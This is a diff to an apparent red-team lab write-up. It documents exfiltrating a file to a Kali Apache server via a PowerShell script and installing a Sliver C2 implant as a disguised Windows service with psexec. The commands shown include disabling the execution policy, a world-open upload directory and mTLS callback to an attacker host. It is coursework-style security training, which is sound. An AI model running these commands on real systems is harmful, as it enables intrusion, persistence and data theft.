@@ -285,7 +285,7 @@ And do ```dir``` to confirm current directory contents
 
 Lastly, do ```.\up.ps1``` to run the exfiltration script!
 
-NOTE: This did not immediately work. I needed to unrestrict my Windows Execution policy with ```Set-ExecutionPolicy Unrestricted``` to run the script, and I needed to replace my python HTTP server with a standard Apache server to get it to accept POST method requests.
+NOTE: This did not immediately work. I needed to unrestrict my Windows Execution policy with ```Set-ExecutionPolicy Unrestricted``` to run the script, and I needed to replace my python HTTP server with a standard Apache server to get it to accept POST method requests, and then I needed to create a directory at /var/www/html/uploads
 
 ![image](https://github.com/user-attachments/assets/b947ff5c-c86b-434e-bba6-3f0bce917e05)
 
@@ -293,4 +293,44 @@ NOTE: This did not immediately work. I needed to unrestrict my Windows Execution
 
 ![image](https://github.com/user-attachments/assets/a2d9006f-2a66-476a-987b-c8e38ea41b22)
 
+Error log that gave me the clue on why it was failing:
 
+![image](https://github.com/user-attachments/assets/6e109e4d-3e21-4400-89b9-7ab1a708caeb)
+
+Creating an open-to-everyone directory at /var/www/html/uploads
+
+![image](https://github.com/user-attachments/assets/7c140d42-febc-4aad-83b5-f0805c63047f)
+
+Success!
+
+![image](https://github.com/user-attachments/assets/ecc019bb-6cd7-40b3-92b3-5ef5822faf28)
+
+## Deliverable #9 - Submit proof of successfully uploading the info.txt file to your Kali System.
+
+![image](https://github.com/user-attachments/assets/c88c0a29-dbd0-417a-a158-e6e4580dfc3c)
+
+![image](https://github.com/user-attachments/assets/c504776a-24d4-4ef8-be16-3842c51145b9)
+
+![image](https://github.com/user-attachments/assets/8f80980c-063f-4f98-8b6d-5eed74e3a0b3)
+
+The file is huge because I put the output of every command in the list in. There is a lot to parse but this could be very useful.
+
+### 2.3. Impact by Deploying a Backdoor
+
+We will be deploying a Windows Service as a backdoor on AD01.
+
+First, we generate a Windows service as an implant with ```profiles new --format service --skip-symbols --mtls 10.0.5.110 win-service```
+
+If you don't have a sliver session with AD01 yet, set one up with ```imp1.exe``` or something
+ 
+![image](https://github.com/user-attachments/assets/e64ade5d-78fa-40cc-b4f6-87d27a4ec034)
+
+Then we generate an infected windows service with ```profiles new --format service --skip-symbols --mtls 10.0.5.110 win-service``` (if you're in a session, you need to leave it first) (also, use your own sliver-server's ip instead of this one)
+
+Go back into the session, and run ```psexec -b C:\\Windows\\System32 -d 'Disk Scheduling Service' -s DskSch.exe -p win-service 10.0.5.5``` to deploy the infected service
+
+![image](https://github.com/user-attachments/assets/a9635f71-a700-4a11-9e8d-867577760370)
+
+Notice, when we do ```sessions``` we can see that there is a new session ```TRADITIONAL_PROFESSOR``` which this infected service generated
+
+![image](https://github.com/user-attachments/assets/14b3e8e4-f729-4e3d-bd4e-4c902921c099)
